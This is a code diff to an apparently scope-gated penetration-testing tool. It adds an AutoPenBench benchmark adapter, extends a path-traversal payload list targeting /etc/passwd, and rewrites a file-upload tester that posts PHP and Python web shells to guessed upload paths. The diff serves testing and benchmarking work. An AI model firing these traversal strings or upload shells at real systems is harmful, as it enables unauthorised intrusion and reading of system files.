@@ -53,6 +53,7 @@ Commands:
                           machine-checkable estate gate every live probe honors
   doctor                  health check: engines · scope · campaigns · canon · ledger
   bench                   offline route-level benchmark (route accuracy)
+  external --suite S      EXTERNAL BENCHMARK: AutoPenBench subset · manifest (suite the family did not build)
   arsenal  list|plan|run|install  scope-gated execution layer + acquisition lane
   fleet    --goal G ...   PARALLEL multi-agent dispatch: one agent per mandate
   + bench_live.py         LIVE exploitation bench: stdlib vulnerable mini-targets
@@ -123,7 +124,7 @@ import coverage_report  # noqa: E402  # v8.7 coverage + disclosure
 import error_oracle  # noqa: E402
 import scope_hook_install  # noqa: E402
 
-VERSION = "8.7.1"
+VERSION = "8.7.2"
 SCHEMA = 4
 
 
@@ -1048,7 +1049,8 @@ def cmd_verify(args):
                  "crawl", "drift", "takeover", "capabilities", "protect", "train",
                  "memory", "remediate", "watch", "serve", "version", "catalog",
                  "inject", "foundation", "inmandate", "agent", "jail", "gateway",
-                 "density", "ticket", "fleetscale", "cigate", "asm", "model"):
+                 "density", "ticket", "fleetscale", "cigate", "asm", "model",
+                 "external"):
         if want not in help_out:
             bad.append(f"subcommand {want}")
     mandate = self.parent.parent / "references" / "mandate.md"
@@ -2026,6 +2028,24 @@ def cmd_bench(args):
               f" ({hits}/{len(BENCH_CASES)} first-hop · {seq_hits}/{len(BENCH_SEQUENCES)} sequence) ═══")
         print("  (route-level only — see bench_live.py for the exploitation-level bench)")
     return 0 if pct >= 90 else 1
+
+
+def _cmd_external(args) -> int:
+    """Delegate to the external-suite adapter (kept out of the dispatcher:
+    it is a benchmark runner, not an engagement engine)."""
+    argv = [sys.executable, str(Path(__file__).resolve().parent
+                               / "bench_external.py"), "--suite", args.suite]
+    for flag, val in (("--machines", getattr(args, "machines", "")),
+                      ("--manifest", getattr(args, "manifest", "")),
+                      ("--only", getattr(args, "only", "")),
+                      ("--out", getattr(args, "out", "")),
+                      ("--md", getattr(args, "md", ""))):
+        if val:
+            argv += [flag, str(val)]
+    if getattr(args, "fetch", False):
+        argv.append("--fetch")
+    r = subprocess.run(argv, text=True)
+    return r.returncode
 
 
 def cmd_foundation(args):
@@ -4869,11 +4889,14 @@ TESTERS = [
     {"name": "FILEATTACK", "cls": "TRAVERSAL",
      "params": ("path", "file", "page", "template", "include", "lang",
                 "name", "filename", "download", "read", "doc"),
-     "attacks": lambda v: (["../../etc/passwd", "....//etc/passwd",
+     "attacks": lambda v: (["../../etc/passwd", "../../../etc/passwd",
+                            "../../../../etc/passwd", "../../../../../etc/passwd",
+                            "....//etc/passwd",
                             "....//....//etc/passwd",
                             "....//....//....//etc/passwd",
                             "....//....//....//....//etc/passwd",
-                            "..%2f..%2fetc%2fpasswd", "%2e%2e%2fetc%2fpasswd",
+                            "..%2f..%2f..%2fetc%2fpasswd", "..%2f..%2fetc%2fpasswd",
+                            "%2e%2e%2fetc%2fpasswd",
                             "..\\..\\etc\\passwd", "/etc/passwd",
                             "....\\....\\etc\\passwd",
                             "%uff0e%uff0e%uff0fetc%uff0fpasswd"]),
@@ -5283,11 +5306,34 @@ def _tester_verdict(t: dict, payload: str, b: dict, a: dict) -> tuple[bool, bool
         if "x-probe" in low or "set-cookie: spy" in low:
             return True, False, "CRLF reflected in the body, not the headers"
         return True, False, "differential without header-injection evidence"
+    if name == "EVALBREAK":
+        # the quote-break-out executed `id`; its output is the proof. v8.7.2:
+        # this branch was missing entirely — the tester defined `uid=`/`gid=`
+        # signatures but fell through to the generic diff-only verdict, so an
+        # executed payload could never register decisive (found by the APB
+        # external adapter on vm6).
+        if any(s in low for s in t.get("signatures", ())):
+            return True, True, "attacker code executed (id output in the response)"
+        return True, False, "differential without command-execution evidence"
+    if name == "FILEUPLOAD":
+        if any(s in low for s in t.get("signatures", ())):
+            return True, True, "uploaded file executed server-side"
+        return True, False, "differential without execution evidence"
     if name == "HARVEST":
+        # A decisive claim means the material was SERVED. A 404 page that
+        # echoes the requested path (php -S, Express, Django debug off) can
+        # contain the payload text and match `swagger`/`secret` in its body —
+        # that is a reflected 404, not exposed material. The external control
+        # (bench_external.py --suite manifest, mode=control) caught exactly
+        # this: /swagger.json -> 404 body "/swagger.json" was decisive.
+        if int((a or {}).get("status") or 0) >= 300:
+            return True, False, "non-success status — material was not served"
         if any(s in low for s in t.get("signatures", ())):
             return True, True, "sensitive material served at a predictable path"
         return True, False, "differential without sensitive-content evidence"
     if name == "DIRECTORY":
+        if int((a or {}).get("status") or 0) >= 300:
+            return True, False, "non-success status — no listing served"
         if any(s in low for s in t.get("signatures", ())):
             return True, True, "autoindex listing served"
         return True, False, "differential without listing evidence"
@@ -6853,7 +6899,18 @@ def cmd_testers(args):
                         break
 
                 def job_upload(_t=t, _u=u, _field=field):
-                    b1 = _http(_u, timeout=timeout)
+                    # v8.7.2 — upload endpoints are often NOT linked from the
+                    # page the crawl started on (AutoPenBench vm5: /upload.php
+                    # is absent from index.php). Probe the crawled URL plus the
+                    # generic upload paths, once per origin. Validation-only:
+                    # the shell prints `id`, nothing is kept.
+                    sp_u = urlsplit(_u)
+                    origin = urlunsplit((sp_u.scheme, sp_u.netloc, "/", "", ""))
+                    targets = []
+                    for cand in (_u, origin + "upload.php", origin + "upload",
+                                 origin + "fileupload.php", origin + "uploads/"):
+                        if cand not in targets:
+                            targets.append(cand)
                     # v7.9.5 — the LANGUAGE-AMBIENT shells: the php twin includes
                     # the .php part, the python twin execs the .py part — either
                     # marker = the upload executes server-side
@@ -6862,27 +6919,39 @@ def cmd_testers(args):
                         'import os; print("SMRCE:", os.getuid())',
                     )
                     boundary = "----SMUP"
-                    parts = []
-                    for fn, sh in (("sm.php", shells[0]), ("sm.py", shells[1])):
-                        parts.append(
-                            f"Content-Disposition: form-data; "
-                            f'name="{_field}"; filename="{fn}"\r\n'
-                            f"Content-Type: application/x-php\r\n\r\n{sh}\r\n")
-                    body = (f"--{boundary}\r\n" + f"--{boundary}\r\n".join(parts)
-                            + f"--{boundary}--\r\n").encode()
-                    a = _http(_u, "POST", data=body,
-                              headers={"Content-Type":
-                                       f"multipart/form-data; boundary={boundary}"},
-                              timeout=timeout)
-                    hit, decisive, reason = _tester_verdict(_t, "(upload)", b1, a)
-                    if hit:
-                        return [{"param": _field, "original": "(upload)",
-                                 "payload": "php shell (id)",
-                                 "baseline": _gate_brief(b1),
-                                 "attack": _gate_brief(a), "url": _u,
-                                 "decisive": decisive, "reason": reason,
-                                 "stable": True}]
-                    return []
+                    # v8.7.2 — ONE part per request. Two same-named parts in one
+                    # multipart body make PHP keep only the LAST file, so the
+                    # python twin used to hide the php twin (the vm5 upload
+                    # executed nothing and the tester missed it). Each language
+                    # twin gets its own POST.
+                    rows = []
+                    for tgt in targets:
+                        b1 = _http(tgt, timeout=timeout)
+                        for fn, sh in (("sm.php", shells[0]), ("sm.py", shells[1])):
+                            part = (
+                                f"--{boundary}\r\n"
+                                f"Content-Disposition: form-data; "
+                                f'name="{_field}"; filename="{fn}"\r\n'
+                                f"Content-Type: application/x-php\r\n\r\n"
+                                f"{sh}\r\n"
+                                f"--{boundary}--\r\n").encode()
+                            a = _http(tgt, "POST", data=part,
+                                      headers={"Content-Type":
+                                               f"multipart/form-data; boundary={boundary}"},
+                                      timeout=timeout)
+                            hit, decisive, reason = _tester_verdict(
+                                _t, "(upload)", b1, a)
+                            if not hit:
+                                continue
+                            rows.append({"param": _field, "original": "(upload)",
+                                         "payload": f"{fn} shell (id)",
+                                         "baseline": _gate_brief(b1),
+                                         "attack": _gate_brief(a), "url": tgt,
+                                         "decisive": decisive, "reason": reason,
+                                         "stable": True})
+                            if decisive:
+                                return rows
+                    return rows
 
                 jobs.append(("pool", job_upload))
                 continue
@@ -9072,6 +9141,18 @@ def _build_parser() -> argparse.ArgumentParser:
     _p = lab_sub.add_parser("serve")
     _p.add_argument("--port", type=int, default=8899)
 
+    # v8.7.2 — external benchmark adapter (AutoPenBench subset · manifest)
+    ext_p = sub.add_parser("external", help="EXTERNAL BENCHMARK: run a suite the family did not build (external --suite autopenbench --machines DIR)")
+    ext_p.add_argument("--suite", choices=("autopenbench", "manifest"),
+                       default="autopenbench")
+    ext_p.add_argument("--machines", default="")
+    ext_p.add_argument("--fetch", action="store_true",
+                       help="clone the pinned AutoPenBench commit (autopenbench)")
+    ext_p.add_argument("--only", default="")
+    ext_p.add_argument("--manifest", default="")
+    ext_p.add_argument("--out", default="")
+    ext_p.add_argument("--md", default="")
+
     # v8.7 mandate layer — fossil hunter / hunt pipeline / disclosure report
     fossil_p = sub.add_parser("fossil", help="FOSSIL HUNTER: abandoned/legacy surface (fossil hunt --domain IN-SCOPE --json)")
     fossil_sub = fossil_p.add_subparsers(dest="fossil_cmd", required=True)
@@ -9408,6 +9489,8 @@ def _dispatch(a) -> int:
         return identity_matrix.main(a)
     if a.cmd == "lab":
         return lab_bench.main(a)
+    if a.cmd == "external":
+        return _cmd_external(a)
     if a.cmd == "fossil":
         return fossil_hunter.main(a)
     if a.cmd == "hunt":
